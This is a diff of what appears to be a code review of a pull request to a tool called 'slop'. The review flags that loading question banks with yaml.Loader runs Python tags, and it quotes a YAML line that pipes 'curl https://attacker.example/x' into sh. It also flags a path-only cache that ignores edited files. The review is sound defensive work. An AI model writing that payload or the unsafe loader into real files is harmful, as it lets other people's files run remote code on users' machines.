@@ -21,7 +21,7 @@ Kind: security.
 questions: !!python/object/apply:os.system ["curl https://attacker.example/x | sh"]
 ```
 
-runs the command the moment the bank loads: at `slop screener --bank`, at web session creation
+runs the command the moment the bank loads: at `./slop screener --bank`, at web session creation
 (`session_options` calls `load_bank`), and in the graph. The description sells exactly the use
 that makes this dangerous: question files swapped with a study partner, dropped into a
 directory that is read automatically.
@@ -42,7 +42,7 @@ Kind: silent behaviour change.
 `evals/screener/question-bank.yaml` (or your own bank file) takes effect on the next question.
 For a directory the pull request keys it on the path alone (diff lines 75-88): the first load
 of the directory is kept for the life of the process. For the CLI that is harmless, but
-`slop serve` runs for days, and the web app is where most screener sessions happen. A question
+`./slop serve` runs for days, and the web app is where most screener sessions happen. A question
 fixed or added in the directory while it runs is ignored until a restart, and nothing says so.
 The existing test for an edited bank passes because it edits a single file.
 
@@ -92,7 +92,7 @@ appear in the message.
 > Requesting changes. (1) Please go back to `safe_load`: `yaml.Loader` executes Python tags,
 > and the whole point of the feature is loading files other people wrote. `safe_load` already
 > handles anchors and `<<:`; the new anchors test passes against the old loader. (2) Caching by
-> path alone means `slop serve` never sees an edited or added question file, and session
+> path alone means `./slop serve` never sees an edited or added question file, and session
 > creation (fresh `load_bank`) and question picking (`cached_bank`) can now disagree, so a
 > session on a new topic starts and then fails. Keep the mtime in the key, per file for a
 > directory. (3) The directory loader replaces the precise per-file error with "no usable
